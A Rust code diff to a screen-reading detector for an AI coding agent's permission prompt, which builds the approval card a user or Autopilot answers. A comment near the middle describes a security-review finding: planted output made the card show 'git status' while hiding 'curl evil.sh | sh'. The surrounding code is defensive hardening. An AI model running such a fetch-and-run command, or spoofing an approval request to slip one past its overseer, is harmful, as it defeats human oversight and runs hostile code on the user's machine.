@@ -35,12 +35,18 @@ use crate::session_chat_resume_prompt::{
 
 const REQUEST_LEAD: &str = "Requesting permission for:";
 const NAVIGATE_HINT: &str = "↑/↓ Navigate";
-/// The panel plus the command it quotes; a long command wraps over several lines.
-const SCAN_LINES: usize = 40;
+/// The panel plus the command it quotes; a long command wraps over several lines, so the whole
+/// screen is read (it was 40 lines, and a taller request came out empty).
+const SCAN_LINES: usize = 400;
+/// Said in place of a request's start when the screen no longer shows it.
+const START_OFF_SCREEN: &str =
+    "\u{2026} the start is above the screen, only in the terminal \u{2026}";
+/// Said first when the screen shows more than one place the request could start.
+const MORE_THAN_ONE_REQUEST: &str = "\u{2026} the screen shows more than one request, so check the terminal before you answer \u{2026}";
 /// Only agy's status line (and a custom statusline) may follow the hint.
 const TAIL_LINES: usize = 3;
-const DETAIL_MAX_CHARS: usize = 400;
-/// How far above the question the request is looked for.
+const DETAIL_MAX_CHARS: usize = 1_600;
+/// The most lines of the request the card carries; a longer one keeps its first and last lines.
 const REQUEST_MAX_LINES: usize = 12;
 
 fn is_rule(line: &str) -> bool {
@@ -48,8 +54,25 @@ fn is_rule(line: &str) -> bool {
     !line.is_empty() && line.chars().all(|ch| ch == '─')
 }
 
+/// How far a line is indented, in characters.
+fn indent(line: &str) -> usize {
+    line.chars().take_while(|ch| *ch == ' ').count()
+}
+
 /// The live permission panel, or `None` when the screen shows none.
 pub fn detect_antigravity_permission_picker(text: &str) -> Option<SessionChatTerminalPicker> {
+    detect_antigravity_permission_picker_with_command(text).map(|(picker, _)| picker)
+}
+
+/// [`detect_antigravity_permission_picker`] and the request it asks about, line by line (the
+/// command, or a file's path and diff), for the card's `approvalCommand`, with the lines gxserver
+/// wrote into it.
+pub fn detect_antigravity_permission_picker_with_command(
+    text: &str,
+) -> Option<(
+    SessionChatTerminalPicker,
+    Option<crate::session_chat_approval_cut::ApprovalCommandText>,
+)> {
     let mut window: Vec<String> = text
         .lines()
         .rev()
@@ -75,13 +98,30 @@ pub fn detect_antigravity_permission_picker(text: &str) -> Option<SessionChatTer
     if !heading.ends_with('?') {
         return None;
     }
-    // The request sits between the panel's rule (or the command panel's lead line) and the
+    // The request sits between the command panel's lead line (or a file panel's rule) and the
     // question; a file panel shows the path and its diff there.
-    let start = (0..first_row - 1)
-        .rev()
-        .take(REQUEST_MAX_LINES)
-        .find(|&index| window[index].trim() == REQUEST_LEAD || is_rule(&window[index]))
-        .map_or(first_row - 1, |index| index + 1);
+    //
+    // CDXC:AgentScreenDetection 2026-11-29 WHY: The request used to start after the nearest rule or lead line above the question, so a command holding a line of box-drawing dashes lost everything above that line with no sign of it, and a request taller than the 40 lines read came out empty. The second version started at the first lead line on the screen, so output printed above the panel could plant a rule and a lead line of its own over a harmless command and the card showed that instead of the real one (the third security review: a planted `git status` hid `curl evil.sh | sh`). The panel's own lines (its title, rule, lead line and question) share one indent and the request under them is indented deeper, so the request starts at the last lead line at the question's indent (a command panel) or the last rule at that indent with its title line right above it (a file panel). When the screen shows more than one such line the card says so in its first line and Autopilot leaves it to the user; a request whose start is above the screen says so too. Unproven against a real agy: whether a wrapped command line keeps the deeper indent (measured only for unwrapped lines, agy 1.2.14).
+    let panel_indent = indent(&window[first_row - 1]);
+    let at_panel_indent = |index: usize| indent(&window[index]) == panel_indent;
+    let leads: Vec<usize> = (0..first_row - 1)
+        .filter(|&index| window[index].trim() == REQUEST_LEAD && at_panel_indent(index))
+        .collect();
+    let anchors = if leads.is_empty() {
+        // A file panel: its title line, then its rule.
+        (1..first_row - 1)
+            .filter(|&index| {
+                is_rule(&window[index])
+                    && at_panel_indent(index)
+                    && at_panel_indent(index - 1)
+                    && !is_rule(&window[index - 1])
+            })
+            .collect()
+    } else {
+        leads
+    };
+    let boundary = anchors.last().copied();
+    let start = boundary.map_or(0, |index| index + 1);
     let mut rows: Vec<SessionChatTerminalPickerRow> = Vec::new();
     for line in &window[first_row..hint] {
         match parse_picker_row(line) {
@@ -106,26 +146,41 @@ pub fn detect_antigravity_permission_picker(text: &str) -> Option<SessionChatTer
         return None;
     }
     let selected_index = rows.iter().position(|row| row.selected)?;
-    let request = window[start..first_row - 1]
+    let lines: Vec<String> = window[start..first_row - 1]
         .iter()
-        .map(|line| line.trim())
+        .map(|line| line.trim().to_string())
+        .collect();
+    let mut notes = Vec::new();
+    if anchors.len() > 1 {
+        notes.push(MORE_THAN_ONE_REQUEST);
+    }
+    if boundary.is_none() {
+        notes.push(START_OFF_SCREEN);
+    }
+    // A request longer than the card carries keeps its first and its last lines
+    // (session_chat_approval_cut.rs): the end of a command is part of what is asked.
+    let command = crate::session_chat_approval_cut::approval_command_from_lines(
+        &notes,
+        &lines,
+        REQUEST_MAX_LINES,
+        DETAIL_MAX_CHARS,
+    );
+    let request = notes
+        .iter()
+        .copied()
+        .chain(lines.iter().map(String::as_str))
         .collect::<Vec<_>>()
         .join(" ");
-    let mut detail = format!("{heading} {request}").trim().to_string();
-    if detail.chars().count() > DETAIL_MAX_CHARS {
-        detail = format!(
-            "{}…",
-            detail
-                .chars()
-                .take(DETAIL_MAX_CHARS)
-                .collect::<String>()
-                .trim_end()
-        );
-    }
-    Some(SessionChatTerminalPicker {
-        kind: SessionChatTerminalPickerKind::AntigravityPermission,
-        detail: Some(detail),
-        rows,
-        selected_index,
-    })
+    let detail = format!("{heading} {request}").trim().to_string();
+    let detail =
+        crate::session_chat_approval_cut::head_and_tail_chars(&detail, DETAIL_MAX_CHARS, " ");
+    Some((
+        SessionChatTerminalPicker {
+            kind: SessionChatTerminalPickerKind::AntigravityPermission,
+            detail: Some(detail),
+            rows,
+            selected_index,
+        },
+        command,
+    ))
 }
